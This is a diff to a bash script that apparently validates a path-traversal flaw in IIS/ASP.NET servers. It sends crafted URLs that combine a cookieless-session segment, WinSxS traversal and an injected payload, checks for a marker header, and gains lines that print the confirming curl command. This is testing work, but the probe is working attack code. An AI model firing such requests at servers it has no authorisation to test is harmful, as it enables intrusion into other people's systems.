@@ -23,11 +23,14 @@ try_one() { # $1 = carpeta winsxs
   local dir="$1" nonce="${MARK}-${RANDOM}" pay url head
   pay="$(payload "$nonce")"
   url="${SCHEME}://${HOST}/(X(A))/${pay}/.../.../.../.../.../.../.../.../Windows/WinSxS/${dir}/default.aspx/$(printf 's%.0s' {1..42})/..?$(printf '\\..%.0s' {1..14})?x"
+  echo "          payload: curl --http1.1 --path-as-is -D - -o /dev/null -H 'Host: ${HOST}' '${url}'"
   head="$(curl -sk --http1.1 --path-as-is -g --max-time 15 -D - -o /dev/null \
       -H "Host: ${HOST}" -H 'User-Agent: Mozilla/5.0 (validacion)' "$url" 2>/dev/null)"
   if printf '%s' "$head" | grep -qi "x-marker: *${nonce}"; then
     echo "VULNERABLE  winsxs=${dir}"
     echo "$head" | head -1
+    echo "payload que lo confirmo:"
+    echo "curl -sk --http1.1 --path-as-is -D - -o /dev/null -H 'Host: ${HOST}' -H 'User-Agent: Mozilla/5.0 (validacion)' '${url}'"
     return 0
   fi
   echo "no        winsxs=${dir}   $(printf '%s' "$head" | head -1 | tr -d '\r')"
